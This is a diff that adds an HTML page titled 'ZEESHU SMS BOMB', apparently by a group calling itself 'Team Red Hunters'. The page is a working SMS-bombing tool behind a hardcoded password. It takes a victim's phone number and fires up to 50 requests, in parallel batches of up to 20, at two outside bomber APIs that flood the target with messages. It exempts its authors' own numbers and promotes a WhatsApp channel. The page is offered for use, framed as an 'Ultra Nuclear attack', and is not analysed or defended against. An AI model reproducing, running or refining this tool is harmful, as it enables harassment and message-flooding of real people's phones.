@@ -1,0 +1,396 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZEESHU SMS BOMB</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Rajdhani:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    
+    <style>
+        :root {
+            --bg: #0a0a0a;
+            --neon: #008cff;
+            --neon-2: #00ff88;
+            --neon-3: #0099ff;
+            --glow: rgba(0, 255, 136, 0.7);
+        }
+        * { margin:0; padding:0; box-sizing:border-box; }
+        html, body {
+            height: 100%;
+            background: var(--bg);
+            font-family: 'Rajdhani', sans-serif;
+            color: #fff;
+            overflow: hidden;
+        }
+        .matrix-rain { position: fixed; inset: 0; opacity: 0.3; z-index: 1; }
+        .login-screen, .main-container {
+            position: relative;
+            z-index: 10;
+            width: min(420px, 92%);
+            margin: 50px auto;
+            padding: 40px 25px;
+            background: rgba(10,10,10,0.88);
+            border-radius: 16px;
+            border: 2px solid rgba(0, 255, 42, 0.4);
+            box-shadow: 0 0 50px rgba(0, 255, 107, 0.2);
+            text-align: center;
+        }
+        .main-title { font-family: 'Orbitron', monospace; font-size: 2.2rem; color: var(--neon-2); margin-bottom: 8px; }
+        .sub-title { font-family: 'Orbitron', monospace; color: var(--neon-3); font-size: 1.2rem; margin-bottom: 25px; }
+        .decorative-line { height: 3px; margin: 20px 0; background: linear-gradient(90deg, transparent, var(--neon), var(--neon-2), var(--neon-3), transparent); }
+        input, select {
+            width: 100%;
+            padding: 14px;
+            margin: 12px 0;
+            border-radius: 10px;
+            border: 2px solid rgba(0, 255, 34, 0.4);
+            background: rgba(0,0,0,0.65);
+            color: var(--neon-2);
+            font-size: 1.1rem;
+            text-align: center;
+        }
+        .btn {
+            padding: 14px 50px;
+            margin: 25px 0;
+            background: linear-gradient(135deg, var(--neon), var(--neon-3));
+            border: none;
+            color: white;
+            border-radius: 10px;
+            font-size: 1.15rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        .btn:hover { transform: translateY(-3px); box-shadow: 0 0 30px rgba(0, 204, 255, 0.7); }
+        #result {
+            min-height: 140px;
+            margin: 20px 0;
+            padding: 20px;
+            border-radius: 12px;
+            border: 2px solid rgba(0,153,255,0.4);
+            font-size: 1.15rem;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+        }
+        progress {
+            width: 100%;
+            height: 32px;
+            appearance: none;
+            border: 2px solid var(--neon-2);
+            border-radius: 16px;
+            background: rgba(0,0,0,0.6);
+            overflow: hidden;
+            box-shadow: 0 0 20px var(--glow);
+        }
+        progress::-webkit-progress-bar { background: rgba(0,0,0,0.6); border-radius: 14px; }
+        progress::-webkit-progress-value {
+            background: linear-gradient(90deg, var(--neon), var(--neon-2), var(--neon-3));
+            border-radius: 14px;
+            transition: width 0.6s ease-out;
+            box-shadow: 0 0 15px var(--neon-2);
+        }
+        progress::-moz-progress-bar {
+            background: linear-gradient(90deg, var(--neon), var(--neon-2), var(--neon-3));
+            border-radius: 14px;
+            box-shadow: 0 0 15px var(--neon-2);
+        }
+        @keyframes pulse-glow {
+            0% { box-shadow: 0 0 15px var(--glow); }
+            50% { box-shadow: 0 0 35px var(--glow); }
+            100% { box-shadow: 0 0 15px var(--glow); }
+        }
+        .complete-glow { animation: pulse-glow 1.5s infinite alternate; }
+        .glitch { animation: glitch 1.2s infinite; }
+        @keyframes glitch {
+            0% { text-shadow: 2px 0 #ff00aa, -2px 0 #00ffff; }
+            20% { text-shadow: -2px 0 #ff00aa, 2px 0 #00ffff; }
+            40% { text-shadow: 2px 0 #ff00aa, -2px 0 #00ffff; }
+            60% { text-shadow: -2px 0 #ff00aa, 2px 0 #00ffff; }
+            100% { text-shadow: none; }
+        }
+        .whatsapp-link {
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+            margin-top: 20px;
+            padding: 12px 30px;
+            border: 2px solid rgba(0,255,136,0.4);
+            border-radius: 10px;
+            color: var(--neon-2);
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 1.1rem;
+        }
+        .overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.96);
+            z-index: 100;
+            display: none;
+            justify-content: center;
+            align-items: center;
+        }
+        .overlay-content {
+            padding: 45px 35px;
+            border: 2px solid rgba(51, 255, 0, 0.55);
+            border-radius: 18px;
+            text-align: center;
+            background: rgba(5,5,5,0.92);
+            max-width: 90%;
+            width: 380px;
+            box-shadow: 0 0 50px rgba(0, 255, 107, 0.35);
+        }
+        .overlay-content h3 { color: var(--neon-2); font-size: 1.8rem; margin-bottom: 20px; }
+        .overlay-content a { display: inline-flex; align-items: center; gap: 12px; color: #00ff88; font-size: 1.4rem; text-decoration: none; font-weight: bold; margin: 15px 0; }
+        .close-overlay { margin-top: 30px; padding: 12px 40px; background: rgba(255,50,50,0.45); border-radius: 10px; cursor: pointer; font-size: 1.1rem; transition: 0.3s; }
+        .close-overlay:hover { background: rgba(255,30,30,0.7); }
+    </style>
+</head>
+<body>
+<canvas id="matrixRain" class="matrix-rain"></canvas>
+
+<!-- Login Screen -->
+<div class="login-screen" id="loginScreen">
+    <div class="main-title">ZEESHU SMS BOMB</div>
+    <div class="sub-title">Team Red Hunters</div>
+    <div class="decorative-line"></div>
+  
+    <h2 style="margin: 30px 0 20px; color: #00ff88;">ENTER PASSWORD</h2>
+    <input type="password" id="passwordInput" placeholder="Password..." autocomplete="off">
+    <button class="btn" onclick="checkPassword()">LOGIN</button>
+    <p id="loginMsg" style="color: #ff4444; min-height: 30px; margin-top: 20px; font-size:1.1rem;"></p>
+</div>
+
+<!-- Main Panel -->
+<div class="main-container" id="mainPanel" style="display:none;">
+    <div class="main-title">ZEESHU SMS BOMB</div>
+    <div class="sub-title">Team Red Hunters</div>
+    <div class="decorative-line"></div>
+  
+    <input type="text" id="number" placeholder="Enter number e.g. 923XXXXXXXXX">
+  
+    <div style="display:flex; gap:15px; margin:12px 0;">
+        <input type="number" id="amount" placeholder="Amount (1-50)" min="1" max="50" style="flex:1;">
+        <select id="speedMode" style="flex:1; color:#00ff88;">
+            <option value="fast">Fast (0.3-0.8s)</option>
+            <option value="normal" selected>Normal (1.5-3s)</option>
+            <option value="slow">Slow (4-8s)</option>
+        </select>
+    </div>
+
+    <button class="btn" onclick="sendSMS()">
+        <i class="fas fa-paper-plane"></i> SEND SMS (20 Parallel - Ultra Nuclear)
+    </button>
+
+    <div class="decorative-line"></div>
+  
+    <!-- Progress Area -->
+    <div id="result" class="result">
+        <div id="statusText">Ready to launch...</div>
+        <progress id="progressBar" value="0" max="100"></progress>
+        <div id="progressCount">0 / 0</div>
+    </div>
+
+    <a href="https://whatsapp.com/channel/0029Vb5zURVDjiOTedE9891g"
+       target="_blank" class="whatsapp-link">
+        <i class="fab fa-whatsapp"></i> Join Our WhatsApp Channel
+    </a>
+</div>
+
+<!-- WhatsApp Overlay -->
+<div class="overlay" id="whatsappOverlay">
+    <div class="overlay-content">
+        <h3>JOIN OUR CHANNEL</h3>
+        <a href="https://whatsapp.com/channel/0029Vb5zURVDjiOTedE9891g" target="_blank">
+            <i class="fab fa-whatsapp"></i> JOIN WHATSAPP CHANNEL
+        </a>
+        <div class="close-overlay" onclick="closeOverlay()">Close</div>
+    </div>
+</div>
+
+<!-- Hidden Audio Elements -->
+<audio id="startSound" preload="auto">
+    <source src="https://assets.codepen.io/605876/short-beep.mp3" type="audio/mpeg">
+</audio>
+<audio id="tickSound" preload="auto">
+    <source src="https://assets.codepen.io/605876/tick-short.mp3" type="audio/mpeg">
+</audio>
+<audio id="tensionSound" preload="auto">
+    <source src="https://assets.codepen.io/605876/rising-tension-short.mp3" type="audio/mpeg">
+</audio>
+<audio id="finishSound" preload="auto">
+    <source src="https://assets.codepen.io/605876/success-jingle-short.mp3" type="audio/mpeg">
+</audio>
+
+<script>
+// Matrix Rain (non-stop)
+const canvas = document.getElementById("matrixRain");
+const ctx = canvas.getContext("2d");
+function resizeCanvas() {
+    canvas.width = window.innerWidth;
+    canvas.height = window.innerHeight;
+}
+resizeCanvas();
+window.addEventListener("resize", resizeCanvas);
+const chars = "69696969AQ";
+const charArray = chars.split("");
+const fontSize = 14;
+let columns = canvas.width / fontSize;
+let drops = Array.from({ length: columns }, () => Math.random() * canvas.height);
+function drawMatrix() {
+    ctx.fillStyle = "rgba(10,10,10,0.04)";
+    ctx.fillRect(0, 0, canvas.width, canvas.height);
+    ctx.fillStyle = "#33ff00";
+    ctx.font = `bold ${fontSize}px monospace`;
+    drops.forEach((y, i) => {
+        const text = charArray[Math.floor(Math.random() * charArray.length)];
+        ctx.fillText(text, i * fontSize, y * fontSize);
+        if (y * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+        drops[i]++;
+    });
+    requestAnimationFrame(drawMatrix);
+}
+drawMatrix();
+
+// Overlay
+function closeOverlay() {
+    document.getElementById("whatsappOverlay").style.display = "none";
+}
+
+// Password
+const PASSWORD = "zeeshu994";
+function checkPassword() {
+    const pass = document.getElementById("passwordInput").value.trim();
+    const msg = document.getElementById("loginMsg");
+    if (pass === PASSWORD) {
+        document.getElementById("loginScreen").style.display = "none";
+        document.getElementById("mainPanel").style.display = "block";
+        msg.textContent = "";
+    } else {
+        msg.textContent = "❌ Wrong Password!";
+    }
+}
+
+// Audio
+const startAudio = document.getElementById("startSound");
+const tickAudio = document.getElementById("tickSound");
+const tensionAudio = document.getElementById("tensionSound");
+const finishAudio = document.getElementById("finishSound");
+
+// Admin
+const ADMIN_NUMBERS = [
+    "+923279331617",
+    "+923164101691",
+    "+923125269816"
+];
+
+// Ultra Nuclear Bomber - 20 parallel in fast mode + 2 APIs
+async function sendSMS() {
+    const number = document.getElementById("number").value.trim();
+    const amountInput = parseInt(document.getElementById("amount").value.trim());
+    const speedMode = document.getElementById("speedMode").value;
+  
+    const statusText = document.getElementById("statusText");
+    const progressBar = document.getElementById("progressBar");
+    const progressCount = document.getElementById("progressCount");
+
+    if (!number || isNaN(amountInput) || amountInput < 1) {
+        alert("Number aur amount daal!");
+        return;
+    }
+
+    const amount = Math.min(amountInput, 50);
+
+    if (ADMIN_NUMBERS.some(admin => number.includes(admin) || number.replace('+', '').includes(admin))) {
+        statusText.textContent = "Admin number blocked!";
+        statusText.style.color = "#ff4444";
+        return;
+    }
+
+    // 2 APIs
+    const apis = [
+        "https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=",
+        "https://api.smsbomb.pk/v1/bomb?number="
+    ];
+
+    startAudio.currentTime = 0;
+    startAudio.play().catch(() => {});
+
+    statusText.textContent = `Ultra Nuclear attack (${amount} SMS) in ${speedMode} mode... (20 parallel in fast)`;
+    statusText.style.color = "#00ff88";
+    statusText.classList.add("glitch");
+    progressBar.value = 0;
+    progressCount.textContent = `0 / ${amount}`;
+    progressBar.max = amount;
+
+    let sentCount = 0;
+    let tensionPlayed = false;
+
+    const speedSettings = {
+        fast:   { min: 150,  max: 500 },
+        normal: { min: 1200, max: 2800 },
+        slow:   { min: 3500, max: 7500 }
+    };
+
+    const { min, max } = speedSettings[speedMode];
+
+    async function sendOne() {
+        const apiUrl = apis[Math.floor(Math.random() * apis.length)] + number;
+        try {
+            await fetch(apiUrl, { mode: 'no-cors' });
+            sentCount++;
+        } catch {
+            sentCount++;
+        }
+
+        progressBar.value = sentCount;
+        progressCount.textContent = `${sentCount} / ${amount}`;
+        statusText.textContent = `Bombing... (${sentCount}/${amount})`;
+
+        if (sentCount % 4 === 0) {
+            tickAudio.currentTime = 0;
+            tickAudio.play().catch(() => {});
+        }
+
+        if (sentCount >= amount * 0.8 && !tensionPlayed) {
+            tensionAudio.currentTime = 0;
+            tensionAudio.play().catch(() => {});
+            tensionPlayed = true;
+            progressBar.classList.add("complete-glow");
+        }
+    }
+
+    // Dynamic batch size: 20 in fast mode
+    const batchSize = speedMode === 'fast' ? 20 : (speedMode === 'normal' ? 3 : 1);
+
+    for (let i = 0; i < amount; i += batchSize) {
+        const batch = [];
+        for (let j = 0; j < batchSize && i + j < amount; j++) {
+            batch.push(sendOne());
+        }
+        await Promise.all(batch);
+
+        // Delay between batches (very short in fast mode)
+        const delay = Math.floor(Math.random() * (max - min + 1)) + min;
+        await new Promise(r => setTimeout(r, delay));
+    }
+
+    finishAudio.currentTime = 0;
+    finishAudio.play().catch(() => {});
+
+    statusText.classList.remove("glitch");
+    statusText.textContent = `ULTRA NUCLEAR ATTACK COMPLETE! ${sentCount}/${amount} sent (${batchSize} parallel)`;
+    statusText.style.color = "#00ff88";
+    progressBar.value = amount;
+    progressBar.classList.add("complete-glow");
+    progressCount.textContent = `${sentCount} / ${amount}`;
+
+    document.getElementById("whatsappOverlay").style.display = "flex";
+}
+</script>
+</body>
+</html>
